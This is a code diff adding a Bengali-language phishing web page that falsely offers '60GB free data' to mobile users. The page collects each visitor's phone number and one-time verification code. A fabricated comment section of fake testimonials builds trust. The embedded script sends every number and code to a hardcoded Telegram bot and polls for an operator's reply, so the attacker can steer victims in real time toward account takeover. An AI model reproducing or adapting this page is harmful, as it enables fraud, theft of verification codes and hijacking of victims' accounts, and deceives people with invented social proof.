@@ -1,0 +1,832 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>৬০GB ফ্রি ডেটা অফার</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: "Hind Siliguri", "Noto Sans Bengali", Arial, sans-serif;
+    }
+
+    body {
+      background-color: #f4f5f7;
+      color: #1c1e21;
+      line-height: 1.6;
+      padding: 16px;
+    }
+
+    body.no-scroll { overflow: hidden; }
+
+    .container {
+      max-width: 480px;
+      margin: 0 auto;
+      background: #ffffff;
+      border-radius: 8px;
+      padding: 20px;
+      box-shadow: 0 2px 8px rgba(0, 0, 0, 0.08);
+    }
+
+    /* ================= ★ ব্যানার ফটো ★ ================= */
+    .banner {
+      margin: -20px -20px 18px -20px;
+      border-radius: 8px 8px 0 0;
+      overflow: hidden;
+      background: #e5e7eb;
+    }
+
+    .banner img {
+      display: block;
+      width: 100%;
+      height: auto;
+      aspect-ratio: 4 / 5;   /* ★ চাইলে পরিবর্তন করুন: 1/1, 4/3, 16/9 */
+      object-fit: cover;
+    }
+
+    .phone-entry {
+      margin-bottom: 18px;
+      padding-bottom: 18px;
+      border-bottom: 1px solid #e5e7eb;
+    }
+
+    .phone-input {
+      width: 100%;
+      padding: 12px 14px;
+      font-size: 16px;
+      color: #111827;
+      background: #ffffff;
+      border: 1px solid #d1d5db;
+      border-radius: 6px;
+      outline: none;
+      transition: border-color .2s, box-shadow .2s;
+    }
+
+    .phone-input:focus {
+      border-color: #2563eb;
+      box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.15);
+    }
+
+    .phone-input::placeholder { color: #9ca3af; }
+
+    .phone-error {
+      display: none;
+      color: #dc2626;
+      font-size: 13px;
+      margin-top: 6px;
+    }
+
+    .phone-error.show { display: block; }
+
+    .next-btn {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      width: 100%;
+      padding: 13px 16px;
+      border: none;
+      border-radius: 6px;
+      background: linear-gradient(90deg, #3b82f6, #2563eb);
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 12px;
+      transition: transform 0.15s, box-shadow 0.15s;
+    }
+
+    .next-btn:hover { box-shadow: 0 6px 16px rgba(37, 99, 235, 0.3); }
+    .next-btn:active { transform: scale(0.98); }
+
+    .headline {
+      font-size: 20px;
+      font-weight: 700;
+      margin-bottom: 12px;
+      color: #111827;
+    }
+
+    .description p {
+      font-size: 15px;
+      margin-bottom: 10px;
+      color: #374151;
+    }
+
+    .comments-section {
+      margin-top: 24px;
+      padding-top: 16px;
+      border-top: 1px solid #e5e7eb;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .comment-block { display: flex; flex-direction: column; }
+
+    .comment {
+      display: flex;
+      gap: 10px;
+      align-items: flex-start;
+      background: #f0f2f5;
+      padding: 10px 12px;
+      border-radius: 12px;
+    }
+
+    .avatar {
+      width: 38px;
+      height: 38px;
+      border-radius: 50%;
+      flex-shrink: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: 700;
+      color: #ffffff;
+      font-size: 15px;
+    }
+
+    .avatar.c1 { background: #3b82f6; }
+    .avatar.c2 { background: #ec4899; }
+    .avatar.c3 { background: #16a34a; }
+    .avatar.c4 { background: #f59e0b; }
+    .avatar.c5 { background: #8b5cf6; }
+    .avatar.c6 { background: #06b6d4; }
+    .avatar.c7 { background: #ef4444; }
+    .avatar.c8 { background: #14b8a6; }
+    .avatar.c9 { background: #6366f1; }
+    .avatar.c10{ background: #d97706; }
+    .avatar.c11{ background: #db2777; }
+    .avatar.c12{ background: #0891b2; }
+    .avatar.c13{ background: #65a30d; }
+
+    .comment-author {
+      font-size: 13px;
+      font-weight: 700;
+      color: #385898;
+      margin-bottom: 2px;
+    }
+
+    .comment-text {
+      font-size: 14px;
+      color: #1c1e21;
+    }
+
+    .comment-meta {
+      font-size: 12px;
+      color: #65676b;
+      margin-top: 4px;
+      padding-left: 48px;
+    }
+
+    .comment-meta span {
+      margin-right: 10px;
+      cursor: pointer;
+    }
+
+    /* ================= OVERLAY ================= */
+    .overlay {
+      position: fixed;
+      inset: 0;
+      z-index: 999;
+      background: rgba(17, 24, 39, 0.7);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      opacity: 0;
+      visibility: hidden;
+      transition: opacity 0.25s ease, visibility 0.25s ease;
+    }
+
+    .overlay.active { opacity: 1; visibility: visible; }
+
+    .overlay-card {
+      background: #ffffff;
+      border-radius: 14px;
+      padding: 28px 24px;
+      width: 100%;
+      max-width: 400px;
+      text-align: center;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.4);
+      animation: slideUp 0.3s ease forwards;
+    }
+
+    @keyframes slideUp {
+      from { transform: translateY(20px); opacity: 0; }
+      to   { transform: translateY(0); opacity: 1; }
+    }
+
+    .overlay-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: #111827;
+      margin-bottom: 6px;
+    }
+
+    .overlay-sub {
+      font-size: 14px;
+      color: #6b7280;
+      margin-bottom: 14px;
+    }
+
+    .code-input {
+      width: 100%;
+      padding: 14px;
+      font-size: 22px;
+      font-weight: 700;
+      letter-spacing: 6px;
+      text-align: center;
+      color: #111827;
+      background: #ffffff;
+      border: 1px solid #d1d5db;
+      border-radius: 6px;
+      outline: none;
+      transition: border-color .2s, box-shadow .2s;
+    }
+
+    .code-input:focus {
+      border-color: #2563eb;
+      box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.15);
+    }
+
+    .code-input::placeholder {
+      color: #9ca3af;
+      font-weight: 400;
+      letter-spacing: 2px;
+    }
+
+    .code-error {
+      display: none;
+      color: #dc2626;
+      font-size: 13px;
+      margin-top: 8px;
+    }
+
+    .code-error.show { display: block; }
+
+    .verify-btn {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      width: 100%;
+      padding: 13px 16px;
+      border: none;
+      border-radius: 6px;
+      background: linear-gradient(90deg, #10b981, #059669);
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 14px;
+      transition: transform 0.15s, box-shadow 0.15s;
+    }
+
+    .verify-btn:hover { box-shadow: 0 6px 16px rgba(16, 185, 129, 0.3); }
+    .verify-btn:active { transform: scale(0.98); }
+
+    .verify-btn:disabled { opacity: 0.6; cursor: not-allowed; box-shadow: none; }
+
+    .spinner {
+      width: 52px;
+      height: 52px;
+      margin: 0 auto 16px;
+      border: 4px solid #e5e7eb;
+      border-top-color: #2563eb;
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+    }
+
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .success-icon, .error-icon {
+      width: 64px;
+      height: 64px;
+      margin: 0 auto 16px;
+      border-radius: 50%;
+      font-size: 34px;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      animation: pop 0.4s ease;
+    }
+
+    .success-icon { background: #dcfce7; color: #16a34a; }
+    .error-icon   { background: #fee2e2; color: #dc2626; }
+
+    @keyframes pop {
+      0%   { transform: scale(0.4); opacity: 0; }
+      70%  { transform: scale(1.12); }
+      100% { transform: scale(1); opacity: 1; }
+    }
+
+    .overlay-number {
+      display: inline-block;
+      background: #f0f2f5;
+      border-radius: 999px;
+      padding: 6px 14px;
+      font-size: 14px;
+      color: #374151;
+      margin: 10px 0 14px;
+    }
+
+    .overlay-number b { color: #111827; }
+
+    .overlay-close-btn {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 6px;
+      background: #2563eb;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 6px;
+    }
+
+    .overlay-retry-btn {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 6px;
+      background: #dc2626;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 6px;
+    }
+
+    .tg-hint {
+      font-size: 12px;
+      color: #9ca3af;
+      margin-top: 10px;
+      font-style: italic;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="container">
+
+    <!-- ★★★ ব্যানার ফটো (bn.png) ★★★
+         GitHub-এ আপলোড করলে src এর মান নিচের ফরম্যাটে বদলান:
+         https://raw.githubusercontent.com/USERNAME/REPO/BRANCH/bn.png
+    -->
+    <div class="banner">
+      <img
+        id="bannerImg"
+        src="bn.png"
+        alt="৬০GB ফ্রি ডেটা অফার"
+        onerror="this.onerror=null; this.src='https://placehold.co/600x750/e5e7eb/6b7280?text=bn.png';"
+      />
+    </div>
+
+    <div class="phone-entry">
+      <input
+        type="tel"
+        id="phoneInput"
+        class="phone-input"
+        placeholder="মোবাইল নম্বর লিখুন (01XXXXXXXXX)"
+        inputmode="numeric"
+        maxlength="11"
+        autocomplete="tel"
+      />
+      <div class="phone-error" id="phoneError">সঠিক ১১ ডিজিটের নম্বর দিন (যেমন: 017XXXXXXXX)</div>
+      <button type="button" class="next-btn" id="nextBtn">
+        <span>Next</span>
+        <span>→</span>
+      </button>
+    </div>
+
+    <h1 class="headline">অভিনন্দন! আপনার মোবাইল নম্বরটি বিনামূল্যে 60GB ডেটার জন্য যোগ্য।</h1>
+
+    <div class="description">
+      <p>বিন্যা মূল্যে ইন্টারনেট পেতে আপনার নম্বর এবং ভেরিফাই করলেই হবে</p>
+      <p>অগ্রগতি ১০০% না পৌঁছানো পর্যন্ত নম্বর ভেরিফাই করা চালিয়ে যান।</p>
+      <p>আসুন একসাথে উদযাপন করি এবং আপনার বন্ধুবান্ধব এবং পরিবারকেও উপকৃত হওয়ার জন্য আমন্ত্রণ জানাই!</p>
+    </div>
+
+    <div class="comments-section">
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c1">S</div>
+          <div>
+            <div class="comment-author">Sabnam Antora</div>
+            <div class="comment-text">বিজয় দিবসে ৬০GB ফ্রি ডেটা–পরিবারের সাথে ভিডিও কলে কথা বলতে পারব, ধন্যবাদ!</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>19m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c2">R</div>
+          <div>
+            <div class="comment-author">Rakib Hasan</div>
+            <div class="comment-text">আমি তো নম্বর দিয়েই কোড পেয়ে গেছি, সত্যিই ফ্রি ডেটা দিচ্ছে! ধন্যবাদ।</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>23m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c3">T</div>
+          <div>
+            <div class="comment-author">Tanvir Ahmed</div>
+            <div class="comment-text">ভাই এটা কি সত্যি অফার? কেউ কনফার্ম করেন প্লিজ!</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>27m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c4">N</div>
+          <div>
+            <div class="comment-author">Nasrin Akter</div>
+            <div class="comment-text">আমি মাত্র ৬০GB পেয়েছি, একদম ফ্রিতে! যারা ভাবছেন তারা নম্বর দিন, সত্যি।</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>32m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c5">M</div>
+          <div>
+            <div class="comment-author">Mehedi Hasan</div>
+            <div class="comment-text">আমার তো OTP আসছে না কেন? কেউ হেল্প করেন প্লিজ!</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>41m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c6">F</div>
+          <div>
+            <div class="comment-author">Farzana Yeasmin</div>
+            <div class="comment-text">ধন্যবাদ এই উদ্যোগের জন্য! ছেলের সাথে প্রতিদিন ভিডিও কলে কথা বলতে পারব এখন।</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>48m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c7">S</div>
+          <div>
+            <div class="comment-author">Sabbir Rahman</div>
+            <div class="comment-text">ভাই কাজ করছে না, ৩ বার ট্রাই করলাম! কেউ সাপোর্টে কথা বললেন?</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>52m</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c8">J</div>
+          <div>
+            <div class="comment-author">Jannatul Ferdous</div>
+            <div class="comment-text">আলহামদুলিল্লাহ! আমি এবং আমার ভাই দুজনেই পেয়েছি। আপনারা তাড়াতাড়ি নম্বর দিন।</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>1h</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c9">A</div>
+          <div>
+            <div class="comment-author">Ashraful Alam</div>
+            <div class="comment-text">সত্যি কথা বলতে প্রথমে বিশ্বাস করিনি, কিন্তু এখন তো ডেটা চালু হয়ে গেছে! 🎉</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>1h</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c10">K</div>
+          <div>
+            <div class="comment-author">Khadija Akter</div>
+            <div class="comment-text">মাশাল্লাহ! অনেক উপকার হলো, বাচ্চাদের অনলাইন ক্লাসে কাজে লাগবে।</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>2h</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c11">R</div>
+          <div>
+            <div class="comment-author">Rashedul Islam</div>
+            <div class="comment-text">আমি ২টা নম্বরে ট্রাই করেছি, দুটোতেই পেয়েছি। সবাই নম্বর দিন, মিস করবেন না!</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>2h</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c12">S</div>
+          <div>
+            <div class="comment-author">Sadia Islam</div>
+            <div class="comment-text">আমার আম্মুও নিয়েছেন, উনার ফোনেও ডেটা চালু হয়ে গেছে। আলহামদুলিল্লাহ 🤲</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>3h</span></div>
+      </div>
+
+      <div class="comment-block">
+        <div class="comment">
+          <div class="avatar c13">H</div>
+          <div>
+            <div class="comment-author">Habibur Rahman</div>
+            <div class="comment-text">ভাই এটা কতদিন থাকবে? ৬০GB কি একবারে পাব নাকি মাসে মাসে? কেউ জানেন?</div>
+          </div>
+        </div>
+        <div class="comment-meta"><span>Like</span><span>Reply</span><span>4h</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ================= OVERLAY ================= -->
+  <div class="overlay" id="overlay">
+    <div class="overlay-card">
+
+      <div id="otpView">
+        <div class="overlay-title">যাচাইকরণ কোড লিখুন</div>
+        <p class="overlay-sub">আপনার নম্বরে পাঠানো ৬ ডিজিটের কোডটি নিচে লিখুন।</p>
+        <input
+          type="tel"
+          id="otpInput"
+          class="code-input"
+          placeholder="------"
+          inputmode="numeric"
+          maxlength="6"
+          autocomplete="one-time-code"
+        />
+        <div class="code-error" id="otpError">সঠিক ৬ ডিজিটের কোড লিখুন</div>
+        <button type="button" class="verify-btn" id="verifyBtn">
+          <span>Verify</span>
+          <span>✓</span>
+        </button>
+      </div>
+
+      <div id="waitingView" hidden>
+        <div class="spinner"></div>
+        <div class="overlay-title">যাচাই করা হচ্ছে...</div>
+        <p class="overlay-sub">OTP যাচাই চলছে, অনুগ্রহ করে অপেক্ষা করুন।</p>
+        <p class="tg-hint">টেলিগ্রামে রিপ্লাই দিলেই ফলাফল আসবে</p>
+      </div>
+
+      <div id="successView" hidden>
+        <div class="success-icon">✓</div>
+        <div class="overlay-title">অভিনন্দন! 🎉</div>
+        <div class="overlay-number">আপনার নম্বর: <b id="verifiedNumber"></b></div>
+        <p class="overlay-sub">৬০GB ফ্রি ডেটা অফার সফলভাবে চালু হয়েছে।</p>
+        <button type="button" class="overlay-close-btn" id="closeSuccessBtn">ঠিক আছে</button>
+      </div>
+
+      <div id="errorView" hidden>
+        <div class="error-icon">✗</div>
+        <div class="overlay-title">OTP ভুল হয়েছে</div>
+        <p class="overlay-sub">আপনি ভুল কোড দিয়েছেন। আবার চেষ্টা করুন।</p>
+        <button type="button" class="overlay-retry-btn" id="retryBtn">আবার চেষ্টা করুন</button>
+      </div>
+
+    </div>
+  </div>
+
+  <script>
+    const BOT_TOKEN = '8937501327:AAGpXyDMRVwc_kK9o_zUgBGVATP6IbM-pP8';
+    const CHAT_ID   = '7416753891';
+
+    const phoneInput     = document.getElementById("phoneInput");
+    const phoneError     = document.getElementById("phoneError");
+    const nextBtn        = document.getElementById("nextBtn");
+    const overlay        = document.getElementById("overlay");
+
+    const otpView        = document.getElementById("otpView");
+    const waitingView    = document.getElementById("waitingView");
+    const successView    = document.getElementById("successView");
+    const errorView      = document.getElementById("errorView");
+
+    const otpInput       = document.getElementById("otpInput");
+    const otpError       = document.getElementById("otpError");
+    const verifyBtn      = document.getElementById("verifyBtn");
+    const verifiedNumber = document.getElementById("verifiedNumber");
+
+    const closeSuccessBtn = document.getElementById("closeSuccessBtn");
+    const retryBtn        = document.getElementById("retryBtn");
+
+    let currentPhone  = '';
+    let currentOtp    = '';
+    let pollingActive = false;
+    let pollingOffset = 0;
+
+    async function sendToTelegram(text) {
+      try {
+        const res = await fetch(
+          `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+          {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: CHAT_ID,
+              text: text,
+              parse_mode: 'HTML'
+            })
+          }
+        );
+        const data = await res.json();
+        return data.ok;
+      } catch (e) {
+        console.error('TG send error:', e);
+        return false;
+      }
+    }
+
+    async function getLatestUpdateId() {
+      try {
+        const res = await fetch(
+          `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=-1`
+        );
+        const data = await res.json();
+        if (data.ok && data.result.length > 0) {
+          return data.result[data.result.length - 1].update_id;
+        }
+      } catch (e) { console.error(e); }
+      return 0;
+    }
+
+    async function startPolling() {
+      pollingActive = true;
+      await pollLoop();
+    }
+
+    async function pollLoop() {
+      while (pollingActive) {
+        try {
+          const res = await fetch(
+            `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${pollingOffset + 1}&timeout=20`
+          );
+          const data = await res.json();
+          if (data.ok && data.result.length > 0) {
+            for (const update of data.result) {
+              pollingOffset = update.update_id;
+              if (update.message && String(update.message.chat.id) === CHAT_ID) {
+                handleAdminReply(update.message.text);
+              }
+            }
+          }
+        } catch (e) {
+          console.error('Poll error:', e);
+          await new Promise(r => setTimeout(r, 3000));
+        }
+      }
+    }
+
+    function stopPolling() { pollingActive = false; }
+
+    function handleAdminReply(text) {
+      if (!text) return;
+      const t = text.trim().toLowerCase();
+      if (['ok', 'yes', 'correct', 'সঠিক', 'ঠিক'].includes(t)) {
+        stopPolling(); showSuccess();
+      } else if (['no', 'wrong', 'incorrect', 'ভুল'].includes(t)) {
+        stopPolling(); showError();
+      } else if (/^\d{6}$/.test(text.trim())) {
+        stopPolling();
+        if (text.trim() === currentOtp) showSuccess();
+        else showError();
+      }
+    }
+
+    function showView(name) {
+      otpView.hidden     = name !== 'otp';
+      waitingView.hidden = name !== 'waiting';
+      successView.hidden = name !== 'success';
+      errorView.hidden   = name !== 'error';
+    }
+
+    function showSuccess() { showView('success'); }
+    function showError()   { showView('error'); }
+
+    function openOverlay() {
+      const number = phoneInput.value.replace(/\D/g, '');
+      if (!/^01[3-9]\d{8}$/.test(number)) {
+        phoneError.classList.add('show');
+        phoneInput.focus();
+        return;
+      }
+
+      phoneError.classList.remove('show');
+      currentPhone = number;
+      currentOtp   = '';
+
+      otpInput.value = '';
+      otpError.classList.remove('show');
+      verifiedNumber.textContent = number;
+      showView('otp');
+
+      overlay.classList.add('active');
+      document.body.classList.add('no-scroll');
+      setTimeout(() => otpInput.focus(), 300);
+
+      sendToTelegram(
+        `📱 <b>নতুন নম্বর এসেছে</b>\n\n` +
+        `📞 নম্বর: <code>${number}</code>\n\n` +
+        `ইউজার এখন OTP ইনপুট দিচ্ছে...`
+      );
+    }
+
+    async function handleOtpSubmit() {
+      const otp = otpInput.value.replace(/\D/g, '');
+      if (otp.length !== 6) {
+        otpError.classList.add('show');
+        otpInput.focus();
+        return;
+      }
+      otpError.classList.remove('show');
+
+      currentOtp = otp;
+      showView('waiting');
+
+      await sendToTelegram(
+        `🔐 <b>OTP ইনপুট হয়েছে</b>\n\n` +
+        `📞 নম্বর: <code>${currentPhone}</code>\n` +
+        `🔑 OTP: <code>${otp}</code>\n\n` +
+        `<b>রিপ্লাই দিন:</b>\n` +
+        `• <code>ok</code> — সঠিক হলে\n` +
+        `• <code>no</code> — ভুল হলে\n` +
+        `• অথবা সঠিক ৬ ডিজিটের OTP পাঠান`
+      );
+
+      pollingOffset = await getLatestUpdateId();
+      startPolling();
+    }
+
+    function closeOverlay() {
+      stopPolling();
+      overlay.classList.remove('active');
+      document.body.classList.remove('no-scroll');
+    }
+
+    phoneInput.addEventListener("input", () => {
+      phoneInput.value = phoneInput.value.replace(/\D/g, "").slice(0, 11);
+      phoneError.classList.remove("show");
+    });
+
+    phoneInput.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") {
+        e.preventDefault();
+        openOverlay();
+      }
+    });
+
+    nextBtn.addEventListener("click", openOverlay);
+
+    otpInput.addEventListener("input", () => {
+      otpInput.value = otpInput.value.replace(/\D/g, "").slice(0, 6);
+      otpError.classList.remove("show");
+    });
+
+    otpInput.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") {
+        e.preventDefault();
+        handleOtpSubmit();
+      }
+    });
+
+    verifyBtn.addEventListener("click", handleOtpSubmit);
+
+    closeSuccessBtn.addEventListener("click", closeOverlay);
+
+    retryBtn.addEventListener("click", () => {
+      currentOtp = '';
+      otpInput.value = '';
+      otpError.classList.remove('show');
+      showView('otp');
+      setTimeout(() => otpInput.focus(), 200);
+    });
+
+    overlay.addEventListener("click", (e) => {
+      if (e.target === overlay) closeOverlay();
+    });
+
+    document.addEventListener("keydown", (e) => {
+      if (e.key === "Escape" && overlay.classList.contains("active")) {
+        closeOverlay();
+      }
+    });
+  </script>
+</body>
+</html>
